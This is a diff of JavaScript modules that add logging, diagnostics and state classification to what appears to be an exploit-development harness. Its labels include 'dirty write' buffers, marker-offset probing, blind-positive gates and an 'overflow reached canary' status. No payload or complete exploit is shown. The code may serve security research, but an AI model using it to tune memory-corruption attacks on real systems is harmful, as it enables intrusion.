++        lines.push("       marker-offset=0x" + markerOffset.toString(16) +
++            " decision=" + campaign.lastMarkerDecision.action +
++            " reason=" + campaign.lastMarkerDecision.reason);
++    } else if (profile === "blind-positive") {
++        lines.push("       blind-gate=" + (result.blindPositiveGate ? "passed" : "failed"));
++    }
++
+     const roleTimings = result.roleTimings;
+ 
+     if (roleTimings) {
+@@ -719,7 +861,12 @@ function createCanaryWaveLogLines({config, profile, result, waveNumber}) {
+ }
+ 
+ function canSuggestTimingAdjustment(campaign, positive, controlsQualified) {
+-    return controlsQualified && campaign.workerStateSafe &&
++    // A timing fit needs repeated samples at one offset, not observations from different candidates.
++    const markerOffsets = campaign.markerProbeOffsets;
++    const repeatedCandidate = markerOffsets.length >= 2 &&
++        markerOffsets.every(offset => offset === markerOffsets[0]);
++
++    return repeatedCandidate && controlsQualified && campaign.workerStateSafe &&
+         !campaign.canaryQualified && !campaign.stoppedByUser &&
+         positive.healthFailures === 0;
+ }
+@@ -754,11 +901,17 @@ function createCanaryCampaignResult({campaign, config, dirtyWriteBuf, dirtyWrite
+         dirtyWritePkt,
+         pinFirstWaveQualified: campaign.pinFirstWaveQualified,
+         pinHandle: campaign.pinHandle,
++        wavesAttempted: campaign.wavesAttempted,
+         wavesJoined: campaign.wavesJoined,
+         wavesStarted: campaign.wavesStarted,
+         workerStateSafe: campaign.workerStateSafe,
+         campaignState,
+         controlsQualified,
++        controlWaves: campaign.controlWaves,
++        markerProbes: campaign.markerProbes,
++        markerProbeOffsets: campaign.markerProbeOffsets.slice(),
++        markerOffset: campaign.markerOffset,
++        blindPositivePassed: campaign.blindPositivePassed,
+         stoppedByUser: campaign.stoppedByUser,
+         workflowStopReason: campaign.workflowStopReason,
+         profileCounts: campaign.profileCounts,
+@@ -799,6 +952,20 @@ function classifyCampaignState(campaign, positive, controlsQualified) {
+         return "flip-qualified";
+     }
+ 
++    if (campaign.workflowStopReason === "control-budget-exhausted") {
++        return "control-budget-exhausted";
++    }
++
++    if (campaign.workflowStopReason === "blind-positive-gate-failed" ||
++        campaign.workflowStopReason === "blind-pre-wave-canary-unhealthy") {
++        return "blind-gate-failed";
++    }
++
++    if (campaign.workflowStopReason?.startsWith("marker-") ||
++        campaign.workflowStopReason === "total-wave-budget-exhausted") {
++        return "marker-search-inconclusive";
++    }
++
+     if (controlsQualified && positive.windows > 0) {
+         return "window-valid-no-flip";
+     }
+diff --git a/src/core/wave/canary-feedback.mjs b/src/core/wave/canary-feedback.mjs
+index 26626d7fd68e452fac338b11fc73780adb629b8b..cc3b4b1ebb3748dd35e6aa721b6887213284ee5d 100644
+--- a/src/core/wave/canary-feedback.mjs
++++ b/src/core/wave/canary-feedback.mjs
+@@ -219,6 +219,20 @@ export function formatWaveVectorLine(record, config) {
+             formatProbeUs(result.w9Probes.preUs));
+     }
+ 
++    if (result.pinDiagnostics) {
++        const pin = result.pinDiagnostics;
++        const persistentBytes = Number.isFinite(pin.persistentBytes)
++            ? String(pin.persistentBytes) : "na";
++        const expectedBytes = Number.isFinite(pin.expectedBytes)
++            ? String(pin.expectedBytes) : "na";
++        parts.push("pin=created:" + (pin.created ? 1 : 0) +
++            ",bytes:" + persistentBytes + "/" + expectedBytes +
++            ",shape:" + (pin.shapeOk ? 1 : 0) +
++            ",cost:" + (pin.costOk ? 1 : 0) +
++            ",window:" + (pin.windowMeasured ? 1 : 0) + "/" + (pin.windowOk ? 1 : 0) +
++            ",restored:" + (pin.restored ? 1 : 0));
++    }
++
+     if (roleTimings) {
+         const ipc = [];
+         for (let i = 0; i < config.roleLabels.length; i++) {
+@@ -248,6 +262,8 @@ export function formatWaveVectorLine(record, config) {
+     parts.push("cnt.btw=" + formatCounterVector(record.betweenStats));
+ 
+     if (result.counterVector) {
++        parts.push("cnt.before=" +
++            formatCounterVector(result.counterVector.before));
+         parts.push("cnt.held=" +
+             formatCounterVector(result.counterVector.held));
+         parts.push("cnt.pre=" +
+diff --git a/src/core/wave/summary.mjs b/src/core/wave/summary.mjs
+index 51b6135875d23ba86122f4837256df19c86137de..d6bb3054033a4095596d9669b639acef96ddb2d6 100644
+--- a/src/core/wave/summary.mjs
++++ b/src/core/wave/summary.mjs
+@@ -71,6 +71,12 @@ function waveStatus(profile, result, verdict) {
+         return result.negativeControl ? "PASS · expected error" : "REJECTED";
+     }
+ 
++    if (profile === "blind-positive") {
++        return result.blindPositiveGate
++            ? "PASS · overflow reached canary"
++            : "REJECTED · blind gate";
++    }
++
+     if (profile === "positive") {
+         if (result.canaryRedirect) {
+             return "QUALIFIED FLIP";
+@@ -123,6 +129,10 @@ function fallbackWaveRejection(result, profile) {
+             ? "canary did not flip" : "window gates did not qualify";
+     }
+ 
++    if (profile === "blind-positive") {
++        return "blind-positive conditions did not qualify";
++    }
++
+     if (result.changedPaths?.length) {
+         return "changed paths: " + result.changedPaths.join(",");
+     }
